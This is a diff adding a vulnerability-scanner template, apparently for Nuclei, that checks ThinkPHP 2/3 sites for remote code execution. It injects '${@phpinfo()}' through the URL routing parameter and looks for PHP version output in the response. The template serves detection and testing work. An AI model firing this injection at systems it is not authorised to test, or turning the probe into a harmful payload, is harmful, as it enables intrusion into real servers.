@@ -1,0 +1,24 @@
+id: thinkphp-2-rce
+info:
+  name: ThinkPHP 2/3 - Remote Code Execution
+  severity: critical
+  tags:
+  - thinkphp
+  - rce
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php?s=/index/index/name/$%7B@phpinfo()%7D'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - PHP Extension
+    - PHP Version
+    - ThinkPHP
+  - type: status
+    status:
+    - 200
